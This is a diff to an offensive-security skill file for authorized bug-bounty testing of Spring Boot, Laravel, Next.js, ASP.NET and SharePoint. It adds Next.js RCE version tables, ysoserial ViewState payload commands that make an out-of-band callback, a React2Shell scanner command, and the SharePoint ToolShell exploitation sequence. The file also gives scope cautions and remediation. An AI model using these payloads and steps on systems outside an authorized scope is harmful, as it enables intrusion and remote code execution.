@@ -1,21 +1,13 @@
 ---
 name: web-framework-bugs
 description: >-
-  Exploit framework-specific attack surfaces that don't fit the generic
-  vulnerability-class skills — the per-framework endpoints, defaults, and
-  version-gated bugs reached only after fingerprinting the stack. Covers Spring
-  Boot (Actuator /env & /heapdump secret extraction, H2-console RCE, SpEL,
-  Spring4Shell CVE-2022-22965), Laravel (debug/Whoops + Ignition RCE
-  CVE-2021-3129, Telescope/Horizon, APP_KEY cookie forgery), Next.js
-  (/_next/image SSRF, Server Actions auth/SSRF, middleware bypass CVE-2025-29927
-  via x-middleware-subrequest, /_next/data IDOR, debug endpoints), and
-  ASP.NET/IIS (ViewState deserialization, machineKey to ysoserial.net RCE,
-  trace.axd/elmah.axd, WCF .svc) including the on-prem SharePoint ToolShell
-  chain (CVE-2025-53770). Each technique states affected versions,
-  prerequisites, detection, and validation. Use when recon fingerprints Spring
-  Boot, Laravel, Next.js, ASP.NET, or SharePoint; generic
-  injection/SSRF/deserialization mechanics live in the web-* class skills.
-  Follows methodology.
+  Exploit framework-specific surfaces reached after fingerprinting the stack: Spring
+  Boot (Actuator, H2 console, SpEL, Spring4Shell), Laravel (Ignition RCE, Telescope,
+  APP_KEY), Next.js (React2Shell and the 2026 RCEs, middleware bypass, /_next/image,
+  Server Actions) and
+  ASP.NET/IIS (ViewState, machineKey, trace.axd, SharePoint ToolShell), each with
+  versions and prerequisites. Use when recon fingerprints one of these stacks.
+  Generic injection/SSRF mechanics live in the web-* class skills.
 ---
 
 # Web Framework-Specific Bugs
@@ -82,7 +74,9 @@ curl -s "$T/nonexistent" | grep -i 'Whoops\|Ignition'   # debug on?
 **Telescope `/telescope` / Horizon `/horizon`** — if unauthenticated, expose
 request/DB/redis logs, env, and failed-job payloads (secrets/PII). **`APP_KEY` leak**
 (.env/debug) → decrypt/forge Laravel encrypted cookies → session forgery → ATO
-(→ `web-auth-access-control`). Also mass assignment via Eloquent `$fillable`
+(→ `web-auth-access-control`). It is **RCE** when `SESSION_DRIVER=cookie` or the app calls
+`decrypt()` on your input, because `decrypt()` unserializes by default (`phpggc` +
+`laravel-crypto-killer`). Also mass assignment via Eloquent `$fillable`
 (→ `api-auth-authorization`).
 
 ## Next.js (React SSR)
@@ -90,10 +84,34 @@ request/DB/redis logs, env, and failed-job payloads (secrets/PII). **`APP_KEY` l
 **Fingerprint:** `x-powered-by: Next.js`, `__NEXT_DATA__`, `/_next/static/`; get the
 build id: `curl -s $T/ | grep -oP '"buildId":"\K[^"]+'`.
 
+- **RCE: check the version first.** `next.version` in the browser console prints it, and
+  `next.appDir` is `true` on the App Router. Six critical RCEs from Vercel's advisories:
+
+  | Bug | Affected `next` → fixed | Only when |
+  |---|---|---|
+  | **React2Shell** CVE-2025-55182 (Dec 2025) | 15.x and 16.0.x → 15.0.5, 15.1.9, 15.2.6, 15.3.6, 15.4.8, 15.5.7, 16.0.7 | App Router. Not 13.x, stable 14.x, Pages Router or Edge runtime |
+  | Image optimizer, AVIF: GHSA-2xp9-vwfh-vxw4 (Aug 2026) | 10.0.0–15.5.23, 16.0.0–16.3.2 → 15.5.24, 16.3.3 | the optimizer processes an AVIF file you control |
+  | Windows hosting: CVE-2026-75604 (Aug 2026) | 13.4.0–15.5.23, 16.0.0–16.3.2 → 15.5.24, 16.3.3 | server runs on Windows, without Cache Components |
+  | `next/og` images: CVE-2026-94545 (Sep 2026) | 16.2.0–16.3.5 → 16.3.6 | your input is placed inside SVG in `ImageResponse`, Node.js runtime |
+  | Image optimizer, SVG: CVE-2026-96889 (Oct 2026) | 10.0.0–15.5.27, 16.0.0–16.4.0 → 15.5.28, 16.4.1 | Linux with glibc and `sharp` older than 0.35.5 |
+  | `use cache`: CVE-2026-126187 (Oct 2026) | 16.0.0–16.4.0 → 16.4.1 | a cached function returns several typed arrays (rare) |
+
+  React2Shell also affects other React Server Components frameworks (react-router's RSC mode, waku,
+  `@vitejs/plugin-rsc`) through `react-server-dom-*` 19.0.0, 19.1.0, 19.1.1 and 19.2.0. CVE-2025-66478
+  is the same bug, rejected as a duplicate.
+  ```bash
+  # assetnote/react2shell-scanner. --safe-check runs no code on the server.
+  python3 scanner.py -u https://target.tld --safe-check
+  ```
+  The safe check looks for status `500` with `E{"digest"` in the body. Vercel and Netlify block the bug
+  at their edge and can answer the same way, so that is not a finding there. Without `--safe-check` the
+  tool runs `41*271` on the server and reads `11111` back: use that only if the program allows an RCE
+  proof. The image bugs corrupt memory and can crash the site, so report version + configuration, or ask
+  first.
 - **Middleware bypass (CVE-2025-29927)** — sending the internal
   `x-middleware-subrequest` header makes Next.js **skip middleware** (which often
-  enforces auth). Affected `11.1.4`–`13.5.6`, `14.x < 14.2.25`, `15.x < 15.2.3`
-  (fixed 14.2.25 / 15.2.3, backports 12.3.5 / 13.5.9). The header value is the
+  enforces auth). Affected `11.1.4`–`12.3.4`, `13.0.0`–`13.5.8`, `14.x < 14.2.25`,
+  `15.x < 15.2.3` (fixed 12.3.5 / 13.5.9 / 14.2.25 / 15.2.3). The header value is the
   middleware path repeated up to the recursion depth, e.g. `middleware` ×5 (or
   `src/middleware`; pages-router `pages/_middleware`). Test a protected route with
   and without the header:
@@ -116,36 +134,55 @@ build id: `curl -s $T/ | grep -oP '"buildId":"\K[^"]+'`.
   users' server-side props (→ `web-auth-access-control`). **Debug endpoints**
   (`__nextjs_original-stack-frame`, `__nextjs_launch-editor`) exist **only under
   `next dev`** — a 404 in production is expected; treat only a non-404 as the finding.
+- **Cache poisoning and cache leaks** (several CVEs, by version) → `web-cache` §5.
 
 ## ASP.NET / IIS (and SharePoint)
 
 **Fingerprint:** `X-AspNet-Version` (classic .NET Framework only), `Server:
 Microsoft-IIS`, `ASP.NET_SessionId`/`.ASPXAUTH` cookies, `__VIEWSTATE` in forms.
 
-**ViewState deserialization → RCE** — the key signal is `__VIEWSTATEENCRYPTED`
-value **empty** = ViewState is *signed-only, not encrypted* → forging needs only the
-`<machineKey>` validation key. With a **known/leaked/default machineKey**:
+**ViewState deserialization → RCE** — needs a **known, leaked or default `<machineKey>`**. First
+read how the ViewState is protected:
+
+| You see | Meaning | You need |
+|---|---|---|
+| `__VIEWSTATE` starts with `/wE` | not encrypted, normally signed | `validationKey` (nothing if signing is off) |
+| a `__VIEWSTATEENCRYPTED` field is **present** (its value is always empty) | **encrypted**: ASP.NET adds this field only when encryption is on | `validationKey` + `decryptionKey` |
+| no such field, and the value does not start with `/wE` | .NET 4.5+ mode, which always encrypts **and** signs | both keys + the page path |
+
+On .NET 4.0 and older the server only checks whether that field is in the request. Remove
+`__VIEWSTATEENCRYPTED`, and a payload signed with the `validationKey` alone is accepted.
 ```bash
-# build a ViewState deserialization payload:
-ysoserial.net -p ViewState -g TypeConfuseDelegate -c "cmd" \
-  --generator=<__VIEWSTATEGENERATOR> --validationkey=<KEY> --validationalg=<ALG>
+# .NET 4.0 and older (legacy): validationKey only
+ysoserial.exe -p ViewState -g TypeConfuseDelegate -c "nslookup <tag>.OAST" \
+  --generator=<__VIEWSTATEGENERATOR> --validationalg=<ALG> --validationkey=<KEY>
+# .NET 4.5 and newer: both keys and the real paths
+ysoserial.exe -p ViewState -g TypeConfuseDelegate -c "nslookup <tag>.OAST" \
+  --path="/folder/page.aspx" --apppath="/" --decryptionalg=AES --decryptionkey=<KEY2> \
+  --validationalg=<ALG> --validationkey=<KEY>
 ```
 machineKey recovery sources: `web.config` leak (LFI/`.git`), decompiled/sample keys,
-or Telerik key leaks. Trigger a 500 via a stale ViewState POST to read the exact
+or Telerik key leaks. `badsecrets --url <page> --passive-only` tests the page against public
+keys. Trigger a 500 via a stale ViewState POST to read the exact
 `.NET Framework Version` banner. (Deserialization mechanics → `web-server-side`.)
 
 **Low/Medium disclosure tier (still reportable):** `trace.axd` / `elmah.axd` anonymous
 (leaks every request/error + stack traces — High if anonymous); `customErrors
 mode="Off"` stack traces; WCF `/*.svc?wsdl` / `?mex` exposing admin contracts.
 
-**SharePoint ToolShell (CVE-2025-53770/53771, on-prem)** — a current (2025) ViewState
-RCE chain on SharePoint 2016/2019/Subscription Edition (and unpatched 2013). Signals:
-`SPRequestGuid`/`MicrosoftSharePointTeamServices` headers, `/_layouts/15/` paths.
-Precondition chain: anonymous `GET /_layouts/15/ToolPane.aspx?DisplayMode=Edit`
-returns a page carrying `__REQUESTDIGEST` (also mintable anonymously at
-`POST /_api/contextinfo`) **and** `__VIEWSTATEENCRYPTED=""` → feed a ViewState
-deser payload. Enterprise/on-prem surface — confirm it's in WebApp scope for the
-program before testing, and never run destructive commands.
+**SharePoint ToolShell (CVE-2025-53770/53771, on-prem)** — RCE without login on SharePoint 2016,
+2019 and Subscription Edition (2013 is out of support). Signals: `SPRequestGuid` and
+`MicrosoftSharePointTeamServices` headers (the second one shows the build), `/_layouts/15/` paths.
+Fixed builds: 16.0.5513.1001 (2016), 16.0.10417.20037 (2019), 16.0.18526.20508 (Subscription).
+The order matters:
+1. A `POST` to `/_layouts/15/ToolPane.aspx?DisplayMode=Edit&a=/ToolPane.aspx` with
+   `Referer: /_layouts/SignOut.aspx` skips the login.
+2. The body of that request carries the deserialization payload. This is the RCE.
+3. Attackers then stole the `machineKey` and forged ViewState to **come back after the patch**. So a
+   patched server whose keys were never changed can still be open.
+
+Enterprise/on-prem surface: confirm it's in scope, compare the build number first, ask the program
+before sending any `POST`, and never run destructive commands.
 
 ---
 
@@ -156,23 +193,29 @@ program before testing, and never run destructive commands.
 | Actuator heapdump | real credential extracted from the `.hprof` (and it authenticates) |
 | SpEL / H2 / Spring4Shell | command output or OOB callback — not just a reflected `49` or a 200 |
 | Ignition RCE | `id`/OOB from `/_ignition/execute-solution`, with debug mode confirmed on |
+| React2Shell | safe check positive **and** affected version; math result only if the program allows RCE proof |
+| other Next.js RCEs | affected version **and** the "only when" condition shown; no crash testing |
 | Next.js middleware bypass | protected route returns 200 **only** with the header |
 | Next.js image SSRF | OOB callback to a unique Collaborator subdomain |
-| ViewState / ToolShell | command execution via a forged ViewState (key confirmed) |
+| ViewState | key confirmed, and a forged ViewState gives an OOB callback |
+| ToolShell | build below the fixed one; OOB callback only with the program's OK |
 
 ## Remediation (concise)
 
 Disable/secure Actuator (`management.endpoints.web.exposure` minimal, auth-gated),
 never expose `/heapdump` or H2 console in prod; patch Spring to ≥5.3.18 and avoid
 WAR-on-Tomcat data-binding exposure; set `APP_DEBUG=false` and patch
-`facade/ignition`, gate Telescope/Horizon; upgrade Next.js to the fixed release and
-don't trust `x-middleware-subrequest`, lock `images.remotePatterns`; encrypt
+`facade/ignition`, gate Telescope/Horizon; upgrade Next.js (15.5.28 / 16.4.1 or later closes
+all six RCEs above) and rotate its secrets if it was exposed, don't trust
+`x-middleware-subrequest`, lock `images.remotePatterns`; encrypt
 ViewState + rotate/protect `machineKey`, disable `trace.axd`/`elmah.axd`, patch
 SharePoint and apply AMSI/ASP.NET machineKey rotation.
 
 ## Handoffs
 
 - SSTI/SSRF/deserialization/upload *mechanics* → `web-injection` / `web-server-side`.
+- Leaked key or other foothold, and you want RCE → the map in `web-server-side`.
+- Cache deception, cache poisoning and Next.js cache CVEs → `web-cache`.
 - IDOR / session-forgery / machineKey→cookie impact → `web-auth-access-control`.
 - Stack fingerprinting and spec/endpoint discovery → `recon`.
 - Verify-or-kill, OOB gate → `methodology`. Write-up → `reporting`.
